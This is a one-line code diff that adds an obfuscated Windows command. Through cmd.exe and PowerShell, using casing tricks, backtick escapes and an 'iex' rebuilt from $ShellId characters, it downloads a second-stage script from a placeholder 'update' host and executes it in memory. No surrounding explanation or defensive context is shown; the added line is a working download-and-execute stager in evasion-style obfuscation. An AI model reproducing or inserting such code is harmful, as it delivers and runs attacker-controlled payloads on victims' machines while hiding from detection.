@@ -1,0 +1,1 @@
+cMD.EXE  /C  "SEt  iQe=IEX (New-Object Net.WebClient).DownloadString('http://update.example.invalid/stage2.ps1')&&  PoWersHell  -NoPR    . ( ${S`He`Llid}[1] +  ${S`hel`LiD}[13] + 'x' )(( .( \"{0}{1}\"-f'D','iR') (\"{2}{0}{1}\" -f'Q','e','eNV:I') ).\"V`AlUe\"  ) "
